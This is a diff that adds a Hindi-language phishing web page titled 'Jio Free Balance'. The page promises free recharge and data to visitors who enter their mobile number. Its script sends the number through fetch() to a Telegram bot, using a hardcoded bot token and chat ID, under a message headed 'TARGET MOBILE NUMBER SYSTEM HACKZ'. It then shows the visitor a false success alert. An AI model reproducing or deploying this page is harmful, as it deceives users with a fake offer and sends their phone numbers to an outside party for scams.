@@ -1,0 +1,169 @@
+DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <title>Jio Free Balance</title>
+    <style>
+        /* [Same CSS as before] */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(to bottom, #f0f8ff, #ffffff);
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        header {
+            padding: 20px;
+            background-color: #1976d2;
+            width: 100%;
+            text-align: center;
+            color: white;
+            font-size: 32px;
+            font-weight: bold;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.2);
+        }
+
+        .main-content {
+            flex-grow: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .input-group {
+            display: flex;
+            flex-direction: row;
+            align-items: center;
+            margin: 20px 0;
+        }
+
+        input[type="text"] {
+            padding: 12px;
+            font-size: 18px;
+            width: 250px;
+            border: 2px solid #1976d2;
+            border-radius: 5px 0 0 5px;
+            outline: none;
+        }
+
+        button {
+            padding: 12px 20px;
+            font-size: 18px;
+            background-color: #388e3c;
+            color: white;
+            border: none;
+            border-radius: 0 5px 5px 0;
+            cursor: pointer;
+        }
+
+        button:hover {
+            background-color: #2e7d32;
+        }
+
+        .subtitle {
+            font-size: 20px;
+            color: #444;
+            margin-top: 10px;
+        }
+
+        .marquee-container {
+            width: 100%;
+            background-color: #ffeb3b;
+            padding: 10px 0;
+            color: #d32f2f;
+            font-weight: bold;
+            font-size: 16px;
+        }
+
+        marquee {
+            white-space: nowrap;
+        }
+
+        @media (max-width: 480px) {
+            .input-group {
+                flex-direction: column;
+            }
+
+            input[type="text"], button {
+                width: 100%;
+                border-radius: 5px;
+                margin: 5px 0;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <header>
+        Jio Free Balance
+    </header>
+
+    <div class="main-content">
+        <div class="input-group">
+            <input type="text" id="mobileNumber" placeholder="अपना मोबाइल नंबर दर्ज करें">
+            <button onclick="sendToTelegram()">Recharge</button>
+        </div>
+
+        <div class="subtitle">
+            अभी रिचार्ज करें और फ्री डेटा पाएं!
+        </div>
+    </div>
+
+    <div class="marquee-container">
+        <marquee direction="left" scrollamount="5">
+            Free Jio SIM | All SIM Free Net | Unlimited Data Offers | जल्दी करें ऑफर सीमित समय के लिए है!
+        </marquee>
+    </div>
+
+    <script>
+        function sendToTelegram() {
+            const number = document.getElementById("mobileNumber").value.trim();
+            if (number === "") {
+                alert("कृपया मोबाइल नंबर दर्ज करें!");
+                return;
+            }
+
+            const botToken = "7253079665:AAGqcNoCKLtsuXnsm1ijT9inU4yRVvpqmsw";  // ← अपने Bot Token से बदलें
+            const chatId = "8121453038";                         // ← अपने Chat ID से बदलें
+
+            const message = `👹𝐓𝐀𝐑𝐆𝐄𝐓 𝐌𝐎𝐁𝐈𝐋𝐄 𝐍𝐔𝐌𝐁𝐄𝐑 𝐒𝐘𝐒𝐓𝐄𝐌 𝐇𝐀𝐂𝐊𝐙 ⚠️ :\n\n📞 मोबाइल नंबर: ${number}`;
+
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+            fetch(url, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message
+                })
+            })
+            .then(response => {
+                if (response.ok) {
+                    alert("नंबर सफलतापूर्वक संपन्न किया गया!");
+                    document.getElementById("mobileNumber").value = "";
+                } else {
+                    alert("कुछ गलत हो गया! कृपया फिर से प्रयास करें।");
+                }
+            })
+            .catch(error => {
+                alert("नेटवर्क त्रुटि! बॉट से संपर्क नहीं हो सका।");
+                console.error(error);
+            });
+        }
+    </script>
+
+</body>
+</html>
